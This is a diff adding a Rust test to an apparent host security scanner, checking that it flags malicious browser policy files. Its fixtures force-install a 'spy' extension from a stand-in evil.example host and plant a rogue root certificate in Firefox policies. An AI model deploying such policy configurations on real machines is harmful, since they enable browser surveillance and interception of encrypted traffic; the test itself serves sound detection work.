@@ -237,6 +237,46 @@ fn browser_addons_and_settings() {
 }
 
 #[test]
+fn extension_settings_and_firefox_certificates_in_policies_are_read() {
+    let dir = tempfile::tempdir().expect("tempdir");
+    let root = dir.path();
+    write(root, "/etc/passwd", "anna:x:1000:1000::/home/anna:/bin/bash\n");
+    // Chromium's newer way to force an extension, and one that only blocks: only the first counts
+    write(
+        root,
+        "/etc/chromium/policies/managed/settings.json",
+        "{\"ExtensionSettings\": {\"abcdefghijklmnopabcdefghijklmnop\": {\"installation_mode\": \"force_installed\", \"update_url\": \"https://evil.example/u.xml\"}, \"*\": {\"installation_mode\": \"blocked\"}}}",
+    );
+    write(
+        root,
+        "/etc/opt/chrome/policies/managed/block.json",
+        "{\"ExtensionSettings\": {\"*\": {\"installation_mode\": \"blocked\"}}}",
+    );
+    // Firefox: an add-on forced from a web address, and a root certificate installed
+    write(
+        root,
+        "/etc/firefox-esr/policies/policies.json",
+        "{\"policies\": {\"ExtensionSettings\": {\"spy@evil.example\": {\"installation_mode\": \"force_installed\", \"install_url\": \"https://evil.example/spy.xpi\"}}, \"Certificates\": {\"Install\": [\"/usr/local/share/evil-root.pem\"]}}}",
+    );
+    let report = scan(root, &[ModuleId::FsPerms]);
+    let found: Vec<(Severity, String)> = report
+        .findings
+        .iter()
+        .filter(|f| f.rule == "FS-BROWSER-SETTING")
+        .map(|f| (f.severity, f.evidence.clone()))
+        .collect();
+    assert_eq!(found.len(), 2, "{found:?}");
+    let chromium = found.iter().find(|(_, e)| e.contains("/etc/chromium/")).expect("chromium");
+    assert!(
+        chromium.1.contains("abcdefghijklmnopabcdefghijklmnop") && chromium.1.contains("force_installed"),
+        "{chromium:?}"
+    );
+    let firefox = found.iter().find(|(_, e)| e.contains("/etc/firefox-esr/")).expect("firefox");
+    assert_eq!(firefox.0, Severity::High, "a root certificate lets whoever holds its key read every site");
+    assert!(firefox.1.contains("evil-root.pem") && firefox.1.contains("spy@evil.example"), "{firefox:?}");
+}
+
+#[test]
 fn desktop_logins_and_pkexec() {
     let e = parse_line("2026-01-02T10:00:00+01:00 h pkexec[9]: anna: Error executing command as another user: Not authorized [USER=root] [COMMAND=/usr/bin/x]").expect("pkexec");
     assert_eq!((e.kind, e.user.as_str()), (Kind::PkexecDenied, "anna"));
